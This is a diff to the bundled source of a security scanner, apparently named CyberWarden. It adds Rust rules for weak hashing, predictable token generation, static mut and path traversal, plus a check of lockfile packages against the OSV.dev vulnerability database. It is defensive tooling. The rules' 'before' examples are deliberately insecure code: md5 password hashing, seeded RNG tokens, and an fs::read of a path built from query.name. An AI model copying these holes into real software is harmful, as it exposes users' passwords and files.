+      (file2, code, out) => {
+        for (const match of findAll(code, /\bmd5\s*::\s*compute\s*\(|\b(?:Md5|Sha1)\s*::\s*(?:new|digest)\s*\(|\bsha1_smol\s*::|\bSha1\s*::\s*from\s*\(/g)) {
+          const line = lineTextAt(code, match.index ?? 0);
+          if (!SECRET_WORD.test(line)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-weak-crypto",
+            severity: /pass|pwd/i.test(line) ? "high" : "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "md5/sha1 is used for a password or secret",
+            description: "md5 and sha1 are fast and broken, so stolen hashes can be cracked quickly and signatures can be forged.",
+            fixDescription: "Use argon2 or bcrypt for passwords, and HMAC-SHA256 for signatures",
+            before: "md5::compute(password)",
+            after: "argon2::Argon2::default().hash_password(password.as_bytes(), &salt)"
+          }));
+        }
+        for (const match of findAll(code, /\bSmallRng\b|\bseed_from_u64\s*\(|\bfastrand\s*::|\bStdRng\s*::\s*seed_from_u64|\bXorShiftRng\b|\boorandom\s*::/g)) {
+          const line = lineTextAt(code, match.index ?? 0);
+          if (!SECRET_WORD.test(line)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-weak-crypto",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "Secret values are made with a predictable random generator",
+            description: "Small or seeded generators are fast but predictable: an attacker who sees a few values can guess the rest, including tokens and reset codes.",
+            fixDescription: "Use rand::rngs::OsRng or rand::thread_rng() for anything secret",
+            before: "let token: u64 = SmallRng::seed_from_u64(now).gen();",
+            after: "let token: u64 = OsRng.gen();"
+          }));
+        }
+      }
+    );
+    staticMutRule = rustRule(
+      {
+        id: "webapp-rs-static-mut",
+        name: "Rust: static mut (unprotected shared data)",
+        description: "Finds static mut globals, which any thread can change at the same time.",
+        severity: "medium"
+      },
+      (file2, code, out) => {
+        for (const match of findAll(code, /\bstatic\s+mut\s+\w+/g)) {
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-static-mut",
+            severity: "medium",
+            file: file2,
+            index: match.index ?? 0,
+            title: "static mut can be changed by two threads at once",
+            description: "A static mut has no lock. Two threads touching it at the same time is undefined behaviour, which can corrupt data or crash. The 2024 edition of Rust warns on every use.",
+            fixDescription: "Use an atomic type, a Mutex/RwLock, or OnceLock/LazyLock",
+            before: "static mut COUNTER: u32 = 0;",
+            after: "static COUNTER: AtomicU32 = AtomicU32::new(0);"
+          }));
+        }
+      }
+    );
+    pathRule2 = rustRule(
+      {
+        id: "webapp-rs-path-traversal",
+        name: "Rust: file paths built from request data",
+        description: "Finds File::open, fs::read, fs::write, fs::remove_file, NamedFile::open and similar given request, query, form or path values.",
+        severity: "high"
+      },
+      (file2, code, out) => {
+        const sinks = /\b(?:File\s*::\s*(?:open|create)|fs\s*::\s*(?:read|read_to_string|write|remove_file|remove_dir_all|copy|rename)|NamedFile\s*::\s*open|ServeFile\s*::\s*new)\s*\(/g;
+        const fromRequest = /\b(?:req|request|query|params|form|payload|path_params|multipart)\s*\.\s*\w+|\bPath\s*\(\s*\w+\s*\)|\.\s*file_name\s*\(\s*\)|\bfilename\b/;
+        for (const match of findAll(code, sinks)) {
+          const args = readCallArgs(code, (match.index ?? 0) + match[0].length - 1);
+          if (!fromRequest.test(args)) continue;
+          out.push(makeLangFinding({
+            ruleId: "webapp-rs-path-traversal",
+            severity: "high",
+            file: file2,
+            index: match.index ?? 0,
+            title: "A file path comes from the request",
+            description: "A visitor can send ../../ in a name to reach files outside the folder you meant, and read secrets or delete files.",
+            fixDescription: "Reject names with .. or slashes, then check the canonical path still starts with your folder",
+            before: 'fs::read(format!("uploads/{}", query.name))',
+            after: 'let p = safe_join("uploads", &query.name)?; fs::read(p)'
+          }));
+        }
+      }
+    );
+    rustRules = [
+      unsafeRule,
+      unwrapRule,
+      commandRule,
+      sqlRule2,
+      tlsRule2,
+      weakCryptoRule2,
+      staticMutRule,
+      pathRule2
     ];
   }
 });
@@ -28211,6 +29562,10 @@ function getBuiltinRules() {
     ...defenseInDepthRules,
     // Web-app rules.
     ...webAppRules,
+    // Python, Rust and package-list rules.
+    ...pythonRules,
+    ...rustRules,
+    ...dependencyRules,
     // Purple-Team hardened rules.
     ...purpleTeamRules
   ];
@@ -28235,6 +29590,9 @@ var init_rules = __esm({
     init_harnesses();
     init_defense_in_depth();
     init_webapp();
+    init_python();
+    init_rust();
+    init_dependencies();
     init_purple_team();
   }
 });
@@ -28554,7 +29912,7 @@ function ruleAppliesToFile(rule, file2) {
   const isWebRule = rule.category === "webapp";
   if (isWebRule) return isWebFile;
   if (!isWebFile) return true;
-  return WEB_SHARED_RULE_IDS.has(rule.id) && (file2.type === "web-code" || file2.type === "web-html");
+  return WEB_SHARED_RULE_IDS.has(rule.id) && WEB_CODE_TYPES.has(file2.type);
 }
 function runRules(files, rules, scanRoot) {
   const findings = [];
@@ -28695,7 +30053,7 @@ function prefixTitle(title, prefix) {
 function withPrefixedDescription(finding, prefix) {
   return finding.description.startsWith(prefix) ? finding : { ...finding, description: `${prefix} ${finding.description}` };
 }
-var WEB_FILE_TYPES, WEB_SHARED_RULE_IDS;
+var WEB_FILE_TYPES, WEB_CODE_TYPES, WEB_SHARED_RULE_IDS;
 var init_scanner = __esm({
   "src/scanner/index.ts"() {
     "use strict";
@@ -28706,7 +30064,18 @@ var init_scanner = __esm({
     init_health();
     init_harness_adapters();
     init_discovery();
-    WEB_FILE_TYPES = /* @__PURE__ */ new Set(["web-code", "web-html", "web-env", "web-gitignore", "web-git-tracked"]);
+    WEB_FILE_TYPES = /* @__PURE__ */ new Set([
+      "web-code",
+      "web-html",
+      "web-env",
+      "web-gitignore",
+      "web-git-tracked",
+      // Python, Rust and package-list files (CyberWarden hardening, Dec 2026)
+      "web-python",
+      "web-rust",
+      "web-manifest"
+    ]);
+    WEB_CODE_TYPES = /* @__PURE__ */ new Set(["web-code", "web-html", "web-python", "web-rust"]);
     WEB_SHARED_RULE_IDS = /* @__PURE__ */ new Set(["secrets-hardcoded"]);
   }
 });
@@ -28742,7 +30111,7 @@ __export(util_exports, {
   defineLazyInternal: () => defineLazyInternal,
   derived: () => derived,
   esc: () => esc,
-  escapeRegex: () => escapeRegex,
+  escapeRegex: () => escapeRegex2,
   explicitlyAborted: () => explicitlyAborted,
   extend: () => extend,
   finalizeIssue: () => finalizeIssue,
@@ -29002,7 +30371,7 @@ function numKeys(data) {
   }
   return keyCount;
 }
-function escapeRegex(str) {
+function escapeRegex2(str) {
   return str.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
 }
 function clone(inst, def, params) {
@@ -30201,7 +31570,7 @@ var init_regexes = __esm({
     ipv4 = /^(?:(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])\.){3}(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])$/;
     ipv6 = /^(([0-9a-fA-F]{1,4}:){7}[0-9a-fA-F]{1,4}|([0-9a-fA-F]{1,4}:){1,7}:|([0-9a-fA-F]{1,4}:){1,6}:[0-9a-fA-F]{1,4}|([0-9a-fA-F]{1,4}:){1,5}(:[0-9a-fA-F]{1,4}){1,2}|([0-9a-fA-F]{1,4}:){1,4}(:[0-9a-fA-F]{1,4}){1,3}|([0-9a-fA-F]{1,4}:){1,3}(:[0-9a-fA-F]{1,4}){1,4}|([0-9a-fA-F]{1,4}:){1,2}(:[0-9a-fA-F]{1,4}){1,5}|[0-9a-fA-F]{1,4}:((:[0-9a-fA-F]{1,4}){1,6})|:((:[0-9a-fA-F]{1,4}){1,7}|:))$/;
     mac = (delimiter) => {
-      const escapedDelim = escapeRegex(delimiter ?? ":");
+      const escapedDelim = escapeRegex2(delimiter ?? ":");
       return new RegExp(`^(?:[0-9A-F]{2}${escapedDelim}){5}[0-9A-F]{2}$|^(?:[0-9a-f]{2}${escapedDelim}){5}[0-9a-f]{2}$`);
     };
     cidrv4 = /^((25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])\.){3}(25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])\/([0-9]|[1-2][0-9]|3[0-2])$/;
@@ -30615,7 +31984,7 @@ var init_checks = __esm({
     });
     $ZodCheckIncludes = /* @__PURE__ */ $constructor("$ZodCheckIncludes", (inst, def) => {
       $ZodCheck.init(inst, def);
-      const escapedRegex = escapeRegex(def.includes);
+      const escapedRegex = escapeRegex2(def.includes);
       const pattern = new RegExp(typeof def.position === "number" ? `^.{${def.position},}${escapedRegex}` : escapedRegex);
       def.pattern = pattern;
       inst._zod.check = (payload) => {
@@ -30634,7 +32003,7 @@ var init_checks = __esm({
     });
     $ZodCheckStartsWith = /* @__PURE__ */ $constructor("$ZodCheckStartsWith", (inst, def) => {
       $ZodCheck.init(inst, def);
-      const pattern = new RegExp(`^${escapeRegex(def.prefix)}.*`);
+      const pattern = new RegExp(`^${escapeRegex2(def.prefix)}.*`);
       def.pattern ?? (def.pattern = pattern);
       inst._zod.check = (payload) => {
         if (payload.value.startsWith(def.prefix))
@@ -30652,7 +32021,7 @@ var init_checks = __esm({
     });
     $ZodCheckEndsWith = /* @__PURE__ */ $constructor("$ZodCheckEndsWith", (inst, def) => {
       $ZodCheck.init(inst, def);
-      const pattern = new RegExp(`.*${escapeRegex(def.suffix)}$`);
+      const pattern = new RegExp(`.*${escapeRegex2(def.suffix)}$`);
       def.pattern ?? (def.pattern = pattern);
       inst._zod.check = (payload) => {
         if (payload.value.endsWith(def.suffix))
@@ -32806,7 +34175,7 @@ var init_schemas = __esm({
       inst._zod.values = valuesSet;
       defineLazyInternal(inst, "pattern", (zod) => {
         const patternValues = getEnumValues(zod.def.entries).filter((k2) => propertyKeyTypes.has(typeof k2));
-        return new RegExp(patternValues.length ? `^(${patternValues.map((o2) => escapeRegex(o2.toString())).join("|")})$` : "^[^\\s\\S]$");
+        return new RegExp(patternValues.length ? `^(${patternValues.map((o2) => escapeRegex2(o2.toString())).join("|")})$` : "^[^\\s\\S]$");
       });
       inst._zod.parse = (payload, _ctx) => {
         const input2 = payload.value;
@@ -32828,7 +34197,7 @@ var init_schemas = __esm({
       inst._zod.values = values;
       defineLazyInternal(inst, "pattern", (zod) => {
         const vals = zod.def.values;
-        return new RegExp(vals.length ? `^(${vals.map((o2) => typeof o2 === "string" ? escapeRegex(o2) : o2 ? escapeRegex(o2.toString()) : String(o2)).join("|")})$` : "^[^\\s\\S]$");
+        return new RegExp(vals.length ? `^(${vals.map((o2) => typeof o2 === "string" ? escapeRegex2(o2) : o2 ? escapeRegex2(o2.toString()) : String(o2)).join("|")})$` : "^[^\\s\\S]$");
       });
       inst._zod.parse = (payload, _ctx) => {
         const input2 = payload.value;
@@ -33101,7 +34470,7 @@ var init_schemas = __esm({
           }
           regexParts.push(cleanRegex(source));
         } else if (part === null || primitiveTypes.has(typeof part)) {
-          regexParts.push(escapeRegex(`${part}`));
+          regexParts.push(escapeRegex2(`${part}`));
         } else {
           throw new Error(`Invalid template literal part: ${part}`);
         }
@@ -50388,9 +51757,9 @@ function buildWorkflow(findings) {
   return { phases };
 }
 function compareFindings(left, right) {
-  return SEVERITY_RANK2[left.severity] - SEVERITY_RANK2[right.severity] || left.file.localeCompare(right.file) || left.id.localeCompare(right.id) || (left.evidence ?? "").localeCompare(right.evidence ?? "");
+  return SEVERITY_RANK3[left.severity] - SEVERITY_RANK3[right.severity] || left.file.localeCompare(right.file) || left.id.localeCompare(right.id) || (left.evidence ?? "").localeCompare(right.evidence ?? "");
 }
-var import_node_fs8, import_node_path13, ZERO_BY_SEVERITY, SEVERITY_RANK2;
+var import_node_fs8, import_node_path13, ZERO_BY_SEVERITY, SEVERITY_RANK3;
 var init_remediation = __esm({
   "src/remediation/index.ts"() {
     "use strict";
@@ -50404,7 +51773,7 @@ var init_remediation = __esm({
       low: 0,
       info: 0
     };
-    SEVERITY_RANK2 = {
+    SEVERITY_RANK3 = {
       critical: 0,
       high: 1,
       medium: 2,
@@ -55575,25 +56944,25 @@ var init_FormData = __esm({
         _FormData_entries.set(this, /* @__PURE__ */ new Map());
         if (entries) {
           deprecateConstructorEntries();
-          entries.forEach(({ name, value, fileName }) => this.append(name, value, fileName));
+          entries.forEach(({ name, value, fileName: fileName2 }) => this.append(name, value, fileName2));
         }
       }
       static [(_FormData_entries = /* @__PURE__ */ new WeakMap(), _FormData_instances = /* @__PURE__ */ new WeakSet(), Symbol.hasInstance)](value) {
         return Boolean(value && isFunction(value.constructor) && value[Symbol.toStringTag] === "FormData" && isFunction(value.append) && isFunction(value.set) && isFunction(value.get) && isFunction(value.getAll) && isFunction(value.has) && isFunction(value.delete) && isFunction(value.entries) && isFunction(value.values) && isFunction(value.keys) && isFunction(value[Symbol.iterator]) && isFunction(value.forEach));
       }
-      append(name, value, fileName) {
+      append(name, value, fileName2) {
         __classPrivateFieldGet3(this, _FormData_instances, "m", _FormData_setEntry).call(this, {
           name,
-          fileName,
+          fileName: fileName2,
           append: true,
           rawValue: value,
           argsLength: arguments.length
         });
       }
-      set(name, value, fileName) {
+      set(name, value, fileName2) {
         __classPrivateFieldGet3(this, _FormData_instances, "m", _FormData_setEntry).call(this, {
           name,
-          fileName,
+          fileName: fileName2,
           append: false,
           rawValue: value,
           argsLength: arguments.length
@@ -55637,7 +57006,7 @@ var init_FormData = __esm({
           yield value;
         }
       }
-      [(_FormData_setEntry = function _FormData_setEntry2({ name, rawValue, append, fileName, argsLength }) {
+      [(_FormData_setEntry = function _FormData_setEntry2({ name, rawValue, append, fileName: fileName2, argsLength }) {
         const methodName = append ? "append" : "set";
         if (argsLength < 2) {
           throw new TypeError(`Failed to execute '${methodName}' on 'FormData': 2 arguments required, but only ${argsLength} present.`);
@@ -55645,15 +57014,15 @@ var init_FormData = __esm({
         name = String(name);
         let value;
         if (isFile(rawValue)) {
-          value = fileName === void 0 ? rawValue : new File3([rawValue], fileName, {
+          value = fileName2 === void 0 ? rawValue : new File3([rawValue], fileName2, {
             type: rawValue.type,
             lastModified: rawValue.lastModified
           });
         } else if (isBlob2(rawValue)) {
-          value = new File3([rawValue], fileName === void 0 ? "blob" : fileName, {
+          value = new File3([rawValue], fileName2 === void 0 ? "blob" : fileName2, {
             type: rawValue.type
           });
-        } else if (fileName) {
+        } else if (fileName2) {
           throw new TypeError(`Failed to execute '${methodName}' on 'FormData': parameter 2 is not of type 'Blob'.`);
         } else {
           value = String(rawValue);
@@ -64491,7 +65860,7 @@ function extractFromConfigFile(file2) {
 function extractFromMcpConfig(content) {
   try {
     const config2 = JSON.parse(content);
-    if (!isRecord3(config2) || !isRecord3(config2.mcpServers)) {
+    if (!isRecord4(config2) || !isRecord4(config2.mcpServers)) {
       return [];
     }
     const servers = config2.mcpServers;
@@ -64514,11 +65883,11 @@ function extractFromMcpConfig(content) {
 function extractFromPackageJson(content, path) {
   try {
     const manifest = JSON.parse(content);
-    if (!isRecord3(manifest)) return [];
+    if (!isRecord4(manifest)) return [];
     const packages = [];
     for (const field of ["dependencies", "devDependencies", "optionalDependencies", "peerDependencies"]) {
       const dependencies = manifest[field];
-      if (!isRecord3(dependencies)) continue;
+      if (!isRecord4(dependencies)) continue;
       for (const [name, spec] of Object.entries(dependencies)) {
         if (!looksLikePackageDependency(name) || typeof spec !== "string") continue;
         packages.push({
@@ -64537,11 +65906,11 @@ function extractFromPackageJson(content, path) {
 function extractFromPackageLock(content, path) {
   try {
     const lockfile = JSON.parse(content);
-    if (!isRecord3(lockfile)) return [];
+    if (!isRecord4(lockfile)) return [];
     const packages = [];
-    if (isRecord3(lockfile.packages)) {
+    if (isRecord4(lockfile.packages)) {
       for (const [location, entry] of Object.entries(lockfile.packages)) {
-        if (!location.startsWith("node_modules/") || !isRecord3(entry)) continue;
+        if (!location.startsWith("node_modules/") || !isRecord4(entry)) continue;
         const name = location.slice("node_modules/".length);
         if (!looksLikePackageDependency(name)) continue;
         packages.push({
@@ -64556,9 +65925,9 @@ function extractFromPackageLock(content, path) {
       return packages;
     }
     const dependencies = lockfile.dependencies;
-    if (!isRecord3(dependencies)) return [];
+    if (!isRecord4(dependencies)) return [];
     for (const [name, entry] of Object.entries(dependencies)) {
-      if (!looksLikePackageDependency(name) || !isRecord3(entry)) continue;
+      if (!looksLikePackageDependency(name) || !isRecord4(entry)) continue;
       packages.push({
         name,
         version: typeof entry.version === "string" ? entry.version : void 0,
@@ -64624,11 +65993,11 @@ function buildPackageDedupeKey(pkg) {
     pkg.gitRef ?? ""
   ].join("|");
 }
-function isRecord3(value) {
+function isRecord4(value) {
   return typeof value === "object" && value !== null && !Array.isArray(value);
 }
 function normalizeServerConfig(value) {
-  if (!isRecord3(value) || typeof value.command !== "string") {
+  if (!isRecord4(value) || typeof value.command !== "string") {
     return null;
   }
   const args = Array.isArray(value.args) ? value.args.filter((arg) => typeof arg === "string") : [];
@@ -65185,6 +66554,286 @@ var import_node_path28 = require("path");
 var import_node_path29 = require("path");
 var import_node_fs24 = require("fs");
 init_scanner();
+init_web_discovery();
+
+// src/supply-chain/osv.ts
+init_dist();
+init_dependencies();
+var MAX_PACKAGES = 5e3;
+var BATCH_SIZE = 1e3;
+var MAX_RESPONSE_BYTES = 20 * 1024 * 1024;
+var DETAIL_CONCURRENCY = 6;
+var SAFE_ID = /^[A-Za-z0-9][A-Za-z0-9._:-]{0,63}$/;
+function baseName2(path) {
+  return (path.replace(/\\/g, "/").split("/").pop() ?? path).toLowerCase();
+}
+function normalizePythonName(name) {
+  return name.toLowerCase().replace(/[-_.]+/g, "-");
+}
+function isExactVersion(version2) {
+  return /^[vV]?\d[\w.+!-]{0,63}$/.test(version2);
+}
+function readToml(content) {
+  try {
+    return parse(content);
+  } catch {
+    return null;
+  }
+}
+function readJson(content) {
+  try {
+    return JSON.parse(content);
+  } catch {
+    return null;
+  }
+}
+function isRecord3(value) {
+  return typeof value === "object" && value !== null && !Array.isArray(value);
+}
+function tomlPackages(content) {
+  const data = readToml(content);
+  const list = data?.package;
+  return Array.isArray(list) ? list.filter(isRecord3) : [];
+}
+function fromCargoLock(file2) {
+  return tomlPackages(file2.content).filter((pkg) => typeof pkg.source === "string" && /crates\.io-index|index\.crates\.io/.test(pkg.source)).map((pkg) => ({ ecosystem: "crates.io", name: String(pkg.name), version: String(pkg.version), file: file2.path }));
+}
+function fromPythonTomlLock(file2) {
+  return tomlPackages(file2.content).filter((pkg) => {
+    const source = isRecord3(pkg.source) ? pkg.source : {};
+    if (typeof source.type === "string" && source.type !== "legacy") return false;
+    return !["virtual", "editable", "path", "directory", "git"].some((key) => key in source);
+  }).map((pkg) => ({ ecosystem: "PyPI", name: normalizePythonName(String(pkg.name)), version: String(pkg.version), file: file2.path }));
+}
+function fromPipfileLock(file2) {
+  const data = readJson(file2.content);
+  if (!isRecord3(data)) return [];
+  const out = [];
+  for (const section of ["default", "develop"]) {
+    const packages = data[section];
+    if (!isRecord3(packages)) continue;
+    for (const [name, info] of Object.entries(packages)) {
+      const version2 = isRecord3(info) && typeof info.version === "string" ? info.version.replace(/^==/, "") : "";
+      if (version2) out.push({ ecosystem: "PyPI", name: normalizePythonName(name), version: version2, file: file2.path });
+    }
+  }
+  return out;
+}
+function parseRequirement(line) {
+  const text = line.replace(/\s+#.*$/, "").split(";")[0].trim();
+  const match = /^([A-Za-z0-9][A-Za-z0-9._-]*)\s*(?:\[[^\]]*\])?\s*===?\s*([^\s,\\]+)$/.exec(text);
+  if (!match) return null;
+  return { name: normalizePythonName(match[1]), version: match[2] };
+}
+function fromRequirements(file2) {
+  return file2.content.replace(/\\\r?\n/g, " ").replace(/\s--hash[=\s]\S+/g, "").split(/\r?\n/).map(parseRequirement).filter((req) => req !== null).map((req) => ({ ecosystem: "PyPI", name: req.name, version: req.version, file: file2.path }));
+}
+function fromPyproject(file2) {
+  const data = readToml(file2.content);
+  const project = isRecord3(data?.project) ? data.project : {};
+  const main = Array.isArray(project.dependencies) ? project.dependencies : [];
+  const optional2 = isRecord3(project["optional-dependencies"]) ? Object.values(project["optional-dependencies"]).flat() : [];
+  return [...main, ...optional2].filter((entry) => typeof entry === "string").map(parseRequirement).filter((req) => req !== null).map((req) => ({ ecosystem: "PyPI", name: req.name, version: req.version, file: file2.path }));
+}
+function fromPackageLock(file2) {
+  const data = readJson(file2.content);
+  if (!isRecord3(data)) return [];
+  const out = [];
+  if (isRecord3(data.packages)) {
+    for (const [path, info] of Object.entries(data.packages)) {
+      if (path === "" || !isRecord3(info) || info.link === true || typeof info.version !== "string") continue;
+      const name = typeof info.name === "string" ? info.name : path.split("node_modules/").pop() ?? "";
+      if (name) out.push({ ecosystem: "npm", name, version: info.version, file: file2.path });
+    }
+    return out;
+  }
+  const walk2 = (deps) => {
+    if (!isRecord3(deps)) return;
+    for (const [name, info] of Object.entries(deps)) {
+      if (!isRecord3(info)) continue;
+      if (typeof info.version === "string") out.push({ ecosystem: "npm", name, version: info.version, file: file2.path });
+      walk2(info.dependencies);
+    }
+  };
+  walk2(data.dependencies);
+  return out;
+}
+function extractLockedPackages(files) {
+  const all = [];
+  for (const file2 of files) {
+    const name = baseName2(file2.path);
+    if (name === "cargo.lock") all.push(...fromCargoLock(file2));
+    else if (name === "poetry.lock" || name === "uv.lock") all.push(...fromPythonTomlLock(file2));
+    else if (name === "pipfile.lock") all.push(...fromPipfileLock(file2));
+    else if (name === "pyproject.toml") all.push(...fromPyproject(file2));
+    else if (name === "package-lock.json") all.push(...fromPackageLock(file2));
+    else if (isRequirementsFile(file2.path)) all.push(...fromRequirements(file2));
+  }
+  const seen = /* @__PURE__ */ new Set();
+  return all.filter((pkg) => {
+    if (!isExactVersion(pkg.version) || !/^[@A-Za-z0-9][\w@./+-]{0,213}$/.test(pkg.name)) return false;
+    const key = `${pkg.ecosystem}|${pkg.name}|${pkg.version}|${pkg.file}`;
+    if (seen.has(key)) return false;
+    seen.add(key);
+    return true;
+  }).slice(0, MAX_PACKAGES);
+}
+async function requestJson(fetchFn, url2, timeoutMs, body) {
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), timeoutMs);
+  try {
+    const response = await fetchFn(url2, {
+      method: body === void 0 ? "GET" : "POST",
+      // Ask for JSON; a plain user agent with no personal details
+      headers: { "Content-Type": "application/json", Accept: "application/json", "User-Agent": "cyberwarden-package-check" },
+      // Only POST requests have a body
+      ...body === void 0 ? {} : { body },
+      signal: controller.signal
+    });
+    if (!response.ok) throw new Error(`OSV answered with HTTP ${response.status}`);
+    const text = await response.text();
+    if (text.length > MAX_RESPONSE_BYTES) throw new Error("OSV answer was too large");
+    return JSON.parse(text);
+  } finally {
+    clearTimeout(timer);
+  }
+}
+function cleanText(value, max = 200) {
+  const text = typeof value === "string" ? value : "";
+  const clean = [...text].map((ch) => {
+    const code = ch.codePointAt(0) ?? 0;
+    return code < 32 || code >= 127 && code <= 159 || code >= 8234 && code <= 8238 || code >= 8294 && code <= 8297 ? " " : ch;
+  }).join("").replace(/\s+/g, " ").trim();
+  return clean.length > max ? `${clean.substring(0, max - 3)}...` : clean;
+}
+function severityFrom(data, id) {
+  if (id.startsWith("MAL-")) return "critical";
+  const label = isRecord3(data.database_specific) && typeof data.database_specific.severity === "string" ? data.database_specific.severity.toUpperCase() : "";
+  if (label === "CRITICAL") return "critical";
+  if (label === "HIGH") return "high";
+  if (label === "MODERATE" || label === "MEDIUM") return "medium";
+  if (label === "LOW") return "low";
+  if (isRecord3(data.database_specific) && data.database_specific.informational) return "low";
+  const vectors = Array.isArray(data.severity) ? data.severity.filter(isRecord3).map((entry) => String(entry.score ?? "")) : [];
+  if (vectors.length > 0) {
+    return vectors.some((v2) => /AV:N/.test(v2) && /\/(?:C|I|A|VC|VI|VA):H/.test(v2)) ? "high" : "medium";
+  }
+  return "medium";
+}
+function compareVersions(a2, b2) {
+  return a2.replace(/^v/i, "").localeCompare(b2.replace(/^v/i, ""), void 0, { numeric: true });
+}
+function fixedVersionFor(data, pkg) {
+  const affected = Array.isArray(data.affected) ? data.affected.filter(isRecord3) : [];
+  for (const entry of affected) {
+    const name = isRecord3(entry.package) ? String(entry.package.name ?? "") : "";
+    if (pkg.ecosystem === "PyPI" ? normalizePythonName(name) !== pkg.name : name !== pkg.name) continue;
+    const candidates = [];
+    for (const range of Array.isArray(entry.ranges) ? entry.ranges.filter(isRecord3) : []) {
+      if (range.type !== "ECOSYSTEM" && range.type !== "SEMVER") continue;
+      for (const event of Array.isArray(range.events) ? range.events.filter(isRecord3) : []) {
+        if (typeof event.fixed === "string" && isExactVersion(event.fixed) && compareVersions(event.fixed, pkg.version) > 0) candidates.push(event.fixed);
+      }
+    }
+    if (candidates.length > 0) return candidates.sort(compareVersions)[0];
+  }
+  return void 0;
+}
+async function inBatches(items, limit, job) {
+  const results = new Array(items.length);
+  let next = 0;
+  const worker = async () => {
+    while (next < items.length) {
+      const index = next++;
+      results[index] = await job(items[index]);
+    }
+  };
+  await Promise.all(Array.from({ length: Math.min(limit, items.length) }, worker));
+  return results;
+}
+var SEVERITY_RANK = { critical: 0, high: 1, medium: 2, low: 3, info: 4 };
+function lineOf3(file2, pkg) {
+  if (!file2) return void 0;
+  const lines = file2.content.split("\n");
+  const index = lines.findIndex((line) => line.includes(pkg.name) && line.includes(pkg.version));
+  const fallback = index === -1 ? lines.findIndex((line) => line.toLowerCase().includes(pkg.name.toLowerCase())) : index;
+  return fallback === -1 ? void 0 : fallback + 1;
+}
+async function checkPackagesWithOsv(files, options = {}) {
+  const packages = extractLockedPackages(files);
+  if (packages.length === 0) return { status: "nothing-to-check", packagesChecked: 0, vulnerablePackages: 0, findings: [] };
+  const fetchFn = options.fetch ?? globalThis.fetch;
+  const timeoutMs = options.timeoutMs ?? 15e3;
+  const baseUrl = (options.baseUrl ?? "https://api.osv.dev").replace(/\/+$/, "");
+  const idsByPackage = packages.map(() => []);
+  try {
+    for (let start = 0; start < packages.length; start += BATCH_SIZE) {
+      const batch = packages.slice(start, start + BATCH_SIZE);
+      const body = JSON.stringify({ queries: batch.map((pkg) => ({ package: { name: pkg.name, ecosystem: pkg.ecosystem }, version: pkg.version })) });
+      const answer = await requestJson(fetchFn, `${baseUrl}/v1/querybatch`, timeoutMs, body);
+      const results = isRecord3(answer) && Array.isArray(answer.results) ? answer.results : null;
+      if (!results || results.length !== batch.length) throw new Error("OSV answer had an unexpected shape");
+      results.forEach((result, i2) => {
+        const vulns = isRecord3(result) && Array.isArray(result.vulns) ? result.vulns : [];
+        idsByPackage[start + i2] = vulns.map((v2) => isRecord3(v2) ? String(v2.id ?? "") : "").filter((id) => SAFE_ID.test(id));
+      });
+    }
+  } catch (error62) {
+    const reason = error62 instanceof Error ? error62.name === "AbortError" ? "OSV didn't answer in time" : error62.message : "unknown network problem";
+    return { status: "offline", packagesChecked: packages.length, vulnerablePackages: 0, error: cleanText(reason, 120), findings: [] };
+  }
+  const uniqueIds = [...new Set(idsByPackage.flat())];
+  const toFetch = uniqueIds.slice(0, options.maxDetails ?? 80);
+  const details = /* @__PURE__ */ new Map();
+  const detailDeadline = Date.now() + (options.detailBudgetMs ?? 45e3);
+  await inBatches(toFetch, DETAIL_CONCURRENCY, async (id) => {
+    if (Date.now() > detailDeadline) {
+      details.set(id, null);
+      return;
+    }
+    try {
+      const data = await requestJson(fetchFn, `${baseUrl}/v1/vulns/${encodeURIComponent(id)}`, timeoutMs);
+      details.set(id, isRecord3(data) ? data : null);
+    } catch {
+      details.set(id, null);
+    }
+  });
+  const findings = [];
+  const fileByPath = new Map(files.map((file2) => [file2.path, file2]));
+  packages.forEach((pkg, i2) => {
+    const ids = idsByPackage[i2];
+    if (ids.length === 0) return;
+    const vulns = ids.map((id) => {
+      const data = details.get(id) ?? null;
+      if (!data) return { id, summary: "", severity: id.startsWith("MAL-") ? "critical" : "high", withdrawn: false };
+      return { id, summary: cleanText(data.summary ?? data.details), severity: severityFrom(data, id), fixed: fixedVersionFor(data, pkg), withdrawn: typeof data.withdrawn === "string" };
+    }).filter((v2) => !v2.withdrawn);
+    if (vulns.length === 0) return;
+    const severity = vulns.reduce((worst, v2) => SEVERITY_RANK[v2.severity] < SEVERITY_RANK[worst] ? v2.severity : worst, "info");
+    const fixes = vulns.map((v2) => v2.fixed).filter((f2) => f2 !== void 0);
+    const fixedIn = fixes.sort(compareVersions).pop();
+    const listed = vulns.slice(0, 5).map((v2) => v2.summary ? `${v2.id}: ${v2.summary}` : v2.id).join("; ");
+    const more = vulns.length > 5 ? ` (and ${vulns.length - 5} more)` : "";
+    const line = lineOf3(fileByPath.get(pkg.file), pkg);
+    findings.push({
+      id: `webapp-vulnerable-package-${pkg.ecosystem}-${pkg.name}-${pkg.version}`,
+      severity,
+      category: "webapp",
+      title: `${pkg.name} ${pkg.version} has ${vulns.length} known security problem${vulns.length === 1 ? "" : "s"}`,
+      description: `OSV.dev lists known security problems in the exact version of ${pkg.name} (${pkg.ecosystem}) this project uses: ${listed}${more}. Attackers look for apps running these versions because the problems are public.`,
+      file: pkg.file,
+      ...line === void 0 ? {} : { line },
+      evidence: `${pkg.name}@${pkg.version}`,
+      fix: {
+        description: fixedIn ? `Update ${pkg.name} to ${fixedIn} or newer, then run the tests` : `Update ${pkg.name} to the newest version, or replace it if no fix exists yet`,
+        before: `${pkg.name} ${pkg.version}`,
+        after: fixedIn ? `${pkg.name} ${fixedIn}` : `${pkg.name} (newest)`,
+        auto: false
+      }
+    });
+  });
+  return { status: "checked", packagesChecked: packages.length, vulnerablePackages: findings.length, findings };
+}
 
 // src/rules/external.ts
 var import_node_fs5 = require("fs");
@@ -67254,7 +68903,7 @@ var CONTROL_MAP = {
